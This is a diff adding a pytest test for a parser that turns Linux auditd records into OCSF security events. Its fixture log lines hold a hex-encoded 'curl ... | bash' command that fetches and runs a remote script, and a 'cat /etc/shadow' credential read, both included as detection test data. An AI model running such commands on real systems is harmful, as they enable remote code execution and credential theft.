@@ -4,7 +4,12 @@ from __future__ import annotations
 import pytest
 
 from app.services import normalizer
-from app.services.parsers.auditd_to_ocsf import AuditdParseError, parse_execve, parse_file_watch
+from app.services.parsers.auditd_to_ocsf import (
+    AuditdParseError,
+    classify_and_parse_auditd_lines,
+    parse_execve,
+    parse_file_watch,
+)
 
 
 @pytest.fixture
@@ -186,3 +191,61 @@ def test_parse_file_watch_malformed_input_raises_exception(malformed_record, err
     """Assert malformed file watch records raise AuditdParseError."""
     with pytest.raises(AuditdParseError, match=error_match):
         parse_file_watch(malformed_record)
+
+
+def test_auditd_grouped_execve_and_file_watch_records():
+    """Verify real multi-line auditd records group by serial, decode hex, and split Process vs File."""
+    # a2 is hex for: curl -s http://198.51.100.45/p | bash
+    hex_cmd = "curl -s http://198.51.100.45/p | bash".encode("utf-8").hex()
+    # proctitle is hex for: /bin/cat\x00/etc/shadow
+    hex_proctitle = b"/bin/cat\x00/etc/shadow".hex()
+    lines = [
+        'type=SYSCALL msg=audit(1760364250.100:501): arch=c000003e syscall=59 success=yes exit=0 a0=55a3b2c1d000 ppid=3032 pid=3100 auid=1000 uid=0 euid=0 tty=pts1 ses=4 comm="bash" exe="/usr/bin/bash" key="exec_watch"',
+        f'type=EXECVE msg=audit(1760364250.100:501): argc=3 a0="/usr/bin/bash" a1="-c" a2={hex_cmd}',
+        'type=CWD msg=audit(1760364250.100:501): cwd="/home/vboxuser"',
+        'type=PATH msg=audit(1760364250.100:501): item=0 name="/usr/bin/bash" inode=1001 mode=0100755 nametype=NORMAL',
+        'type=PATH msg=audit(1760364250.100:501): item=1 name="/lib64/ld-linux-x86-64.so.2" inode=1002 mode=0100755 nametype=NORMAL',
+        'type=EOE msg=audit(1760364250.100:501): ',
+        # Second event (serial 502): File watch on /etc/shadow
+        'type=SYSCALL msg=audit(1760364252.890:502): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c ppid=3100 pid=3105 auid=1000 uid=0 euid=0 tty=pts1 ses=4 comm="cat" exe="/usr/bin/cat" key="cred_access"',
+        'type=CWD msg=audit(1760364252.890:502): cwd="/home/vboxuser"',
+        'type=PATH msg=audit(1760364252.890:502): item=0 name="/etc/shadow" inode=2002 mode=0100640 nametype=NORMAL',
+        f'type=PROCTITLE msg=audit(1760364252.890:502): proctitle={hex_proctitle}',
+        'type=EOE msg=audit(1760364252.890:502): ',
+        # Recognised non-target auditd record (serial 503)
+        'type=CRED_REFR msg=audit(1760364253.000:503): pid=3105 uid=0 auid=1000 msg=\'op=PAM:setcred acct="root"\'',
+        # Incomplete EXECVE group without SYSCALL (serial 504)
+        'type=EXECVE msg=audit(1760364254.000:504): argc=1 a0="/usr/bin/id"',
+    ]
+
+    results = classify_and_parse_auditd_lines(lines)
+    assert len(results) == 4
+
+    # Group 501 -> single Process Activity event (NOT 5 events)
+    r501 = results[0]
+    assert r501.status == "parsed"
+    ev501 = r501.event
+    assert ev501["class_uid"] == 1007
+    assert ev501["process"]["cmd_line"] == "/usr/bin/bash -c curl -s http://198.51.100.45/p | bash"
+    assert ev501["user"]["name"] == "1000"
+    assert ev501["unmapped"]["auditd"]["serial"] == "501"
+    assert ev501["unmapped"]["auditd"]["cwd"] == "/home/vboxuser"
+    assert len(ev501["unmapped"]["auditd"]["paths"]) == 2
+    assert len(ev501["unmapped"]["auditd"]["raw_lines"]) == 6
+
+    # Group 502 -> File Activity event on /etc/shadow
+    r502 = results[1]
+    assert r502.status == "parsed"
+    ev502 = r502.event
+    assert ev502["class_uid"] == 1001
+    assert ev502["file"]["path"] == "/etc/shadow"
+    assert ev502["process"]["file"]["path"] == "/usr/bin/cat"
+    assert ev502["unmapped"]["auditd"]["serial"] == "502"
+    assert ev502["unmapped"]["auditd"]["proctitle"] == "/bin/cat /etc/shadow"
+
+    # Group 503 -> ignored non-target record
+    assert results[2].status == "ignored"
+
+    # Group 504 -> incomplete group rejected with diagnostic
+    assert results[3].status == "rejected"
+    assert "missing SYSCALL" in results[3].reason
